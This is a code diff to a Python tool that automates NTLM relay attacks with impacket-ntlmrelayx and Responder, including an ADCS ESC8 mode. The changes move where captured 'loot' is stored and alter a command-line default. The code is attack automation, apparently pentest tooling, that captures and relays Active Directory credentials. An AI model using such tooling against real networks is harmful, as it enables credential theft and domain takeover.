@@ -166,7 +166,14 @@ def target_url(mode: str, dc_ip: str, ca_ip: str, template: str) -> str:
     return _MODE_SPECS[mode]["url"].format(dc_ip=dc_ip, ca_ip=ca_ip, template=template)
 
 
-def relay_argv(mode: str, relay_ip: str, target_file: Path, sessions_dir: Path, template: str) -> list[str]:
+def relay_argv(
+    mode: str,
+    relay_ip: str,
+    target_file: Path,
+    sessions_dir: Path,
+    template: str,
+    loot_dir: Path | None = None,
+) -> list[str]:
     """Build the ``ntlmrelayx`` argv with real (verified) server flags.
 
     The catalogue previously passed ``--no-wsman-server`` and
@@ -175,6 +182,7 @@ def relay_argv(mode: str, relay_ip: str, target_file: Path, sessions_dir: Path, 
     ADCS ESC8 keeps HTTP on 80 and disables SMB.
     """
     disabled = _DISABLED_ADCS_SERVERS if mode == "adcs" else _DISABLED_SERVERS
+    output_dir = loot_dir or (sessions_dir / "relay" / "loot")
     argv = [
         "impacket-ntlmrelayx",
         "-ip",
@@ -182,7 +190,7 @@ def relay_argv(mode: str, relay_ip: str, target_file: Path, sessions_dir: Path, 
         "-tf",
         str(target_file),
         "-of",
-        str(sessions_dir / "relay" / "loot"),
+        str(output_dir),
         *disabled,
     ]
     argv.extend(str(item).format(template=template) for item in _MODE_SPECS[mode]["extra"])
@@ -363,7 +371,8 @@ def start(
     url = target_url(mode, dc_ip, ca_ip, template)
     targets = directory / "targets.txt"
     targets.write_text(url + "\n", encoding="utf-8")
-    argv = relay_argv(mode, relay_ip, targets, sessions, template)
+    loot_dir = directory / "loot"
+    argv = relay_argv(mode, relay_ip, targets, sessions, template, loot_dir=loot_dir)
     relay_log = directory / "ntlmrelayx.log"
     started_epoch = time.time()
     log_offset = relay_log.stat().st_size if relay_log.is_file() else 0
@@ -402,7 +411,7 @@ def start(
         "relay_log": str(relay_log),
         "responder_log": str(responder_log),
         "responder_copy": responder_copy,
-        "loot_dir": str(sessions / "relay" / "loot"),
+        "loot_dir": str(loot_dir),
         "log_offset": log_offset,
         "started_epoch": started_epoch,
         "started_at": datetime.now(UTC).strftime("%Y-%m-%dT%H:%M:%SZ"),
@@ -449,7 +458,7 @@ def collect(
     if not state:
         raise ValueError(f"no listener state under {directory}; run start first")
     log_path = Path(state.get("relay_log", "") or directory / "ntlmrelayx.log")
-    loot_dir = Path(state.get("loot_dir", "") or Path(sessions_dir) / "relay" / "loot")
+    loot_dir = Path(state.get("loot_dir", "") or directory / "loot")
     since_epoch = float(state.get("started_epoch", 0) or 0)
     log_offset = int(state.get("log_offset", 0) or 0)
     deadline = time.monotonic() + max(0, int(wait_sec))
@@ -545,7 +554,7 @@ def main() -> None:
         item.add_argument("--rhost", default="")
         item.add_argument("--relay-ip", default="")
         item.add_argument("--dc-ip", default=str(defaults.get("dc_ip", "") or ""))
-        item.add_argument("--ca-ip", default=str(defaults.get("ca_name", "") or ""))
+        item.add_argument("--ca-ip", default="")
         item.add_argument("--template", default=str(defaults.get("template_name", "") or DEFAULT_ADCS_TEMPLATE))
         item.add_argument("--interface", default=str(defaults.get("device", "") or DEFAULT_INTERFACE))
         item.add_argument("--sessions-dir", default=str(DEFAULT_SESSIONS))
